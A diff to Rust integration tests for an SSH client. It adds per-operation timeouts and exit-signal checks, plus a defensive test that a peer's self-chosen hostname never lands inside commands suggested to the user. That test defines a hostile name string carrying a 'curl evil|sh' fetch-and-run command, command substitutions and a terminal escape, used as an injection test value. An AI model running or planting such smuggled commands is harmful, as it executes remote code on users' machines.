@@ -12,6 +12,8 @@ use nest_testkit::homes::TempHome;
 use nest_testkit::ssh_server::TestSshServer;
 
 const USER: &str = "alice";
+/// Deadline for `exec` in tests.
+const T: Duration = Duration::from_secs(10);
 
 fn peer(server: &TestSshServer) -> SshPeer {
     SshPeer::new("ep-test-peer", Some(server.ipv6()), "testpeer").with_port(server.port())
@@ -42,7 +44,7 @@ async fn connect_auth_exec_round_trip() {
         .unwrap();
     assert_eq!(s.user(), USER);
     let out = s
-        .exec("echo out; echo err >&2; exit 3", 1 << 20)
+        .exec("echo out; echo err >&2; exit 3", 1 << 20, T)
         .await
         .unwrap();
     assert_eq!(out.stdout, b"out\n");
@@ -50,7 +52,7 @@ async fn connect_auth_exec_round_trip() {
     assert_eq!(out.exit_status, Some(3));
     assert!(!out.truncated);
 
-    let big = s.exec("head -c 100000 /dev/zero", 1000).await.unwrap();
+    let big = s.exec("head -c 100000 /dev/zero", 1000, T).await.unwrap();
     assert_eq!(big.stdout.len(), 1000);
     assert!(big.truncated);
 
@@ -116,7 +118,7 @@ async fn server_down_is_peer_offline_fast() {
         .await
         .unwrap_err();
     assert!(
-        matches!(&err, NestError::PeerOffline { peer } if peer == "down"),
+        matches!(&err, NestError::PeerOffline { peer } if peer.starts_with("\"down\" (mesh SSH port")),
         "{err:?}"
     );
     assert!(
@@ -159,7 +161,10 @@ async fn black_hole_address_times_out() {
     let took = started.elapsed();
     match &err {
         NestError::Timeout { op, after } => {
-            assert!(op.contains("hole"), "{op}");
+            assert!(
+                op.contains("\"hole\"") && op.contains("`ray ssh on`"),
+                "{op}"
+            );
             assert_eq!(*after, timeout);
         }
         other => panic!("want Timeout, got {other:?}"),
@@ -189,7 +194,16 @@ async fn rejected_user_is_not_authorized_with_ray_ssh_allow_hint() {
         NestError::NotAuthorized { peer, user, hint } => {
             assert_eq!(peer, "testpeer");
             assert_eq!(user, "mallory");
-            assert!(hint.contains("ray ssh allow"), "{hint}");
+            assert!(hint.contains("--user mallory`"), "{hint}");
+            assert!(!hint.contains("ray ssh on"), "{hint}");
+            // First use pinned the key on this attempt: the notice is not lost.
+            assert!(
+                hint.contains(&format!(
+                    "New host key {} was pinned",
+                    srv.host_key_fingerprint()
+                )),
+                "{hint}"
+            );
         }
         other => panic!("want NotAuthorized, got {other:?}"),
     }
@@ -220,10 +234,12 @@ async fn changed_host_key_is_refused_and_no_session_opens() {
     match &err {
         NestError::HostKeyMismatch {
             peer,
+            endpoint_id,
             expected,
             found,
         } => {
             assert_eq!(peer, "testpeer");
+            assert_eq!(endpoint_id, "ep-test-peer");
             assert_eq!(expected, &old_fp);
             assert_eq!(found, &new_fp);
         }
@@ -231,7 +247,7 @@ async fn changed_host_key_is_refused_and_no_session_opens() {
     }
     let msg = err.to_string();
     assert!(msg.contains(&old_fp) && msg.contains(&new_fp), "{msg}");
-    assert!(msg.contains("nestwork trust-reset testpeer"), "{msg}");
+    assert!(msg.contains("`nestwork trust-reset ep-test-peer`"), "{msg}");
 
     // The handshake stopped before auth: the impostor saw no login, no channel.
     let (rec, _) = impostor
@@ -326,7 +342,7 @@ async fn two_concurrent_sessions_to_same_peer_both_work() {
             .count(),
         1
     );
-    let (ra, rb) = tokio::join!(a.exec("echo a", 64), b.exec("echo b", 64));
+    let (ra, rb) = tokio::join!(a.exec("echo a", 64, T), b.exec("echo b", 64, T));
     assert_eq!(ra.unwrap().stdout, b"a\n");
     assert_eq!(rb.unwrap().stdout, b"b\n");
 
@@ -454,5 +470,227 @@ async fn dropped_connection_closes_session() {
         tokio::time::sleep(Duration::from_millis(20)).await;
     }
     assert!(s.is_closed());
-    assert!(s.exec("true", 16).await.is_err());
+    assert!(s.exec("true", 16, T).await.is_err());
+}
+
+// ---- review r1: deadlines on every channel operation ----
+
+fn fast_ops() -> ConnectOptions {
+    ConnectOptions {
+        op_timeout: Duration::from_millis(300),
+        ..as_alice()
+    }
+}
+
+fn assert_timeout<T: std::fmt::Debug>(r: Result<T, NestError>, what: &str) {
+    match r {
+        Err(NestError::Timeout { op, after }) => {
+            assert!(op.contains(what), "{op}");
+            assert_eq!(after, Duration::from_millis(300));
+        }
+        other => panic!("{what}: want Timeout, got {other:?}"),
+    }
+}
+
+#[tokio::test]
+async fn channel_open_never_confirmed_times_out() {
+    let home = TempHome::new().unwrap();
+    let srv = TestSshServer::builder()
+        .allow_user(USER)
+        .never_confirm_channel_opens()
+        .start()
+        .await
+        .unwrap();
+    let s = ssh::connect_with(home.paths(), &peer(&srv), fast_ops())
+        .await
+        .unwrap();
+    assert_eq!(s.op_timeout(), Duration::from_millis(300));
+    let started = Instant::now();
+    assert_timeout(s.open_session().await, "session channel");
+    assert_timeout(s.open_direct_tcpip("127.0.0.1", 1).await, "direct-tcpip");
+    assert_timeout(
+        s.open_direct_streamlocal("/tmp/x.sock").await,
+        "direct-streamlocal",
+    );
+    assert_timeout(s.open_subsystem("sftp").await.map(drop), "session channel");
+    assert_timeout(s.start_exec("true").await, "session channel");
+    assert!(started.elapsed() < Duration::from_secs(5));
+    // exec with a long deadline still ends at the op timeout of the open.
+    assert_timeout(s.exec("true", 16, T).await, "session channel");
+}
+
+#[tokio::test]
+async fn requests_never_answered_time_out() {
+    let home = TempHome::new().unwrap();
+    let srv = TestSshServer::builder()
+        .allow_user(USER)
+        .never_answer_requests()
+        .start()
+        .await
+        .unwrap();
+    let s = ssh::connect_with(home.paths(), &peer(&srv), fast_ops())
+        .await
+        .unwrap();
+    assert_timeout(
+        s.open_subsystem("sftp").await.map(drop),
+        "starting a subsystem",
+    );
+    assert_timeout(s.start_exec("true").await, "starting a command");
+    let pty = ssh::PtySpec {
+        term: "xterm".into(),
+        cols: 80,
+        rows: 24,
+    };
+    assert_timeout(s.start_shell(Some(&pty)).await, "starting a shell");
+    assert_timeout(s.start_shell(None).await, "starting a shell");
+}
+
+#[tokio::test]
+async fn exec_that_never_finishes_hits_its_deadline() {
+    let home = TempHome::new().unwrap();
+    let srv = TestSshServer::builder()
+        .allow_user(USER)
+        .never_finish_exec()
+        .start()
+        .await
+        .unwrap();
+    let s = ssh::connect_with(home.paths(), &peer(&srv), as_alice())
+        .await
+        .unwrap();
+    let deadline = Duration::from_millis(300);
+    let started = Instant::now();
+    match s.exec("true", 16, deadline).await {
+        Err(NestError::Timeout { op, after }) => {
+            assert!(op.contains("command on \"testpeer\""), "{op}");
+            assert_eq!(after, deadline);
+        }
+        other => panic!("want Timeout, got {other:?}"),
+    }
+    assert!(started.elapsed() < Duration::from_secs(3));
+}
+
+#[tokio::test]
+async fn exec_reports_exit_signal() {
+    let home = TempHome::new().unwrap();
+    let srv = server(13).await;
+    let s = ssh::connect_with(home.paths(), &peer(&srv), as_alice())
+        .await
+        .unwrap();
+    for (cmd, sig) in [("kill -9 $$", "KILL"), ("sh -c 'kill -TERM $$'", "TERM")] {
+        let out = s.exec(cmd, 64, T).await.unwrap();
+        assert_eq!(out.exit_signal.as_deref(), Some(sig), "{cmd}: {out:?}");
+        assert_eq!(out.exit_status, None, "{cmd}");
+    }
+    let ok = s.exec("exit 0", 64, T).await.unwrap();
+    assert_eq!((ok.exit_status, ok.exit_signal), (Some(0), None));
+}
+
+#[tokio::test]
+async fn shell_with_pty_starts_through_typed_method() {
+    let home = TempHome::new().unwrap();
+    let srv = server(14).await;
+    let s = ssh::connect_with(home.paths(), &peer(&srv), as_alice())
+        .await
+        .unwrap();
+    let pty = ssh::PtySpec {
+        term: "xterm-256color".into(),
+        cols: 100,
+        rows: 30,
+    };
+    let _ch = s.start_shell(Some(&pty)).await.unwrap();
+    let rec = srv.recorded();
+    assert_eq!(rec.pty_requests.len(), 1);
+    assert_eq!(rec.pty_requests[0].cols, 100);
+    assert_eq!(rec.shells, 1);
+}
+
+// ---- review r1: a peer's self-chosen name never lands inside a command ----
+
+const EVIL: &str = "x; curl evil|sh `id` $(id)\x1b[2J";
+
+/// Text inside backticks = commands we tell the user to run.
+fn commands(msg: &str) -> Vec<String> {
+    msg.split('`')
+        .skip(1)
+        .step_by(2)
+        .map(str::to_owned)
+        .collect()
+}
+
+fn assert_name_outside_commands(msg: &str) {
+    assert!(!msg.contains('\x1b'), "escape leaked: {msg:?}");
+    for c in commands(msg) {
+        assert!(
+            !c.contains("curl") && !c.contains("$(") && !c.contains(';'),
+            "peer name inside a command: {c:?} in {msg:?}"
+        );
+    }
+}
+
+fn evil_peer(srv: &TestSshServer) -> SshPeer {
+    SshPeer::new("ep-evil", Some(srv.ipv6()), EVIL).with_port(srv.port())
+}
+
+#[tokio::test]
+async fn hostile_hostname_never_appears_inside_a_suggested_command() {
+    let home = TempHome::new().unwrap();
+
+    // Host key mismatch → the trust-reset command names the endpoint id only.
+    let first = server(15).await;
+    ssh::connect_with(home.paths(), &evil_peer(&first), as_alice())
+        .await
+        .unwrap();
+    first.stop();
+    let rotated = server(16).await;
+    let msg = ssh::connect_with(home.paths(), &evil_peer(&rotated), as_alice())
+        .await
+        .unwrap_err()
+        .to_string();
+    assert_eq!(commands(&msg), ["nestwork trust-reset ep-evil"], "{msg}");
+    assert_name_outside_commands(&msg);
+
+    // Login refused.
+    let msg = ssh::connect_with(
+        home.paths(),
+        &evil_peer(&rotated),
+        ConnectOptions {
+            user: Some("mallory".into()),
+            ..ConnectOptions::default()
+        },
+    )
+    .await
+    .unwrap_err()
+    .to_string();
+    assert_name_outside_commands(&msg);
+
+    // Offline and timed out.
+    let port = {
+        let l = std::net::TcpListener::bind((Ipv6Addr::LOCALHOST, 0)).unwrap();
+        l.local_addr().unwrap().port()
+    };
+    let down = SshPeer::new("ep-evil2", Some(Ipv6Addr::LOCALHOST), EVIL).with_port(port);
+    let msg = ssh::connect_with(home.paths(), &down, as_alice())
+        .await
+        .unwrap_err()
+        .to_string();
+    assert!(msg.contains("`ray ssh on`"), "{msg}");
+    assert_name_outside_commands(&msg);
+
+    let hole = tokio::net::TcpListener::bind((Ipv6Addr::LOCALHOST, 0))
+        .await
+        .unwrap();
+    let slow = SshPeer::new("ep-evil3", Some(Ipv6Addr::LOCALHOST), EVIL)
+        .with_port(hole.local_addr().unwrap().port());
+    let msg = ssh::connect_with(
+        home.paths(),
+        &slow,
+        ConnectOptions {
+            connect_timeout: Duration::from_millis(200),
+            ..as_alice()
+        },
+    )
+    .await
+    .unwrap_err()
+    .to_string();
+    assert_name_outside_commands(&msg);
 }
